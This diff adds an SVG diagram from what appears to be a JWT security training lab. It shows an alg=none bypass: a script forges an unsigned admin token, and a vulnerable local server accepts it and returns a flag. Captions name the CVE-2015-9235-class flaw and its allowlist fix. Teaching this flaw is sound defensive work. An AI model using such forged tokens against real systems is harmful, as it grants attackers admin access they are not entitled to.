@@ -1,0 +1,73 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1280 680" font-family="'Inter', 'Helvetica Neue', Arial, sans-serif">
+  <defs>
+    <filter id="shadow" x="-5%" y="-5%" width="110%" height="115%">
+      <feGaussianBlur in="SourceAlpha" stdDeviation="4"/>
+      <feOffset dx="0" dy="3" result="offsetblur"/>
+      <feComponentTransfer><feFuncA type="linear" slope="0.25"/></feComponentTransfer>
+      <feMerge><feMergeNode/><feMergeNode in="SourceGraphic"/></feMerge>
+    </filter>
+    <marker id="arrow-red" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+      <path d="M 0 0 L 10 5 L 0 10 z" fill="#dc2626"/>
+    </marker>
+    <marker id="arrow-green" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+      <path d="M 0 0 L 10 5 L 0 10 z" fill="#059669"/>
+    </marker>
+  </defs>
+  <rect width="1280" height="680" fill="#f8fafc"/>
+  <text x="640.0" y="46" text-anchor="middle" font-size="24" font-weight="700" fill="#0f172a">Attack #1 — alg=none bypass</text>
+  <text x="640.0" y="74" text-anchor="middle" font-size="14" font-family="'Inter', 'Helvetica Neue', Arial, sans-serif" fill="#64748b">A token with alg=&quot;none&quot; and an empty signature is accepted by the vulnerable verifier.</text>
+  <g filter="url(#shadow)">
+<rect x="80" y="120" width="1120" height="460" rx="10" fill="#0f172a" stroke="#dc2626" stroke-width="2.5"/>
+<rect x="80" y="120" width="1120" height="34" rx="10" fill="#1e293b"/>
+<rect x="80" y="144" width="1120" height="10" fill="#1e293b"/>
+</g>
+<circle cx="98" cy="137" r="6" fill="#ef4444"/>
+<circle cx="118" cy="137" r="6" fill="#f59e0b"/>
+<circle cx="138" cy="137" r="6" fill="#10b981"/>
+<text x="640.0" y="142" text-anchor="middle" font-size="12" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" fill="#94a3b8">attacker ~ jwtseclab</text>
+<rect x="1052.0" y="127" width="138.0" height="20" rx="10" fill="#7f1d1d"/><text x="1121.0" y="141" text-anchor="middle" font-size="10" font-weight="700" font-family="'Inter', 'Helvetica Neue', Arial, sans-serif" fill="#fecaca">VULNERABLE :4000</text>
+<text x="98" y="176" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" xml:space="preserve">
+<tspan fill="#67e8f9">$ </tspan>
+<tspan fill="#e2e8f0">./attacks/01-alg-none.sh</tspan>
+</text>
+<text x="98" y="196" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" fill="#4ade80">[+] Forged token:</text>
+<text x="98" y="216" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" xml:space="preserve">
+<tspan fill="#f87171">eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0</tspan>
+</text>
+<text x="98" y="236" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" xml:space="preserve">
+<tspan fill="#f87171">.</tspan>
+<tspan fill="#f472b6">eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJhZG1pbiIsIm</tspan>
+</text>
+<text x="98" y="256" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" xml:space="preserve">
+<tspan fill="#f472b6">lhdCI6MTc3NjgwMDE1MiwiZXhwIjoxNzc2ODAzNzUyLCJpc3MiOiJqd3RzZW</tspan>
+</text>
+<text x="98" y="276" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" xml:space="preserve">
+<tspan fill="#f472b6">NsYWItdnVsbiIsImF1ZCI6Imp3dHNlY2xhYi1jbGllbnRzIn0</tspan>
+</text>
+<text x="98" y="296" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" xml:space="preserve">
+<tspan fill="#f472b6"></tspan>
+<tspan fill="#e2e8f0">.</tspan>
+<tspan fill="#94a3b8">← empty signature</tspan>
+</text>
+<text x="98" y="316" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" fill="#e2e8f0"></text>
+<text x="98" y="336" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="400" fill="#4ade80">[+] Calling /admin:</text>
+<text x="98" y="356" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace" font-size="13" font-weight="700" xml:space="preserve">
+<tspan fill="#e2e8f0">{&quot;secret&quot;:</tspan>
+<tspan fill="#facc15">&quot;flag{admin-area-vulnerable}&quot;</tspan>
+<tspan fill="#e2e8f0">}</tspan>
+</text>
+      <g>
+        <path d="M 1080 415 C 1130 415, 1160 390, 1170 350" fill="none" stroke="#f59e0b" stroke-width="2" stroke-dasharray="4 4" marker-end="url(#arrow-red)"/>
+        <rect x="820" y="595" width="440" height="46" rx="8" fill="#fffbeb" stroke="#f59e0b"/>
+        <text x="840" y="616" font-size="12" font-weight="700" fill="#78350f">Third segment is empty.</text>
+        <text x="840" y="633" font-size="11" fill="#78350f" font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace">alg="none" means no signature — and the server honored it.</text>
+      </g>
+    
+      <g>
+        <rect x="80" y="595" width="720" height="46" rx="8" fill="#ffffff" stroke="#e2e8f0"/>
+        <text x="100" y="616" font-size="12" font-weight="700" fill="#0f172a">Vulnerability: CVE-2015-9235-class — verifier trusts the token-supplied <tspan font-family="'JetBrains Mono', 'Fira Code', 'Menlo', monospace">alg</tspan> header.</text>
+        <text x="100" y="633" font-size="11" fill="#475569">Fix (secure-api): algorithm allowlist = {"RS256"} — the "none" code path does not exist.</text>
+      </g>
+    
+</svg>
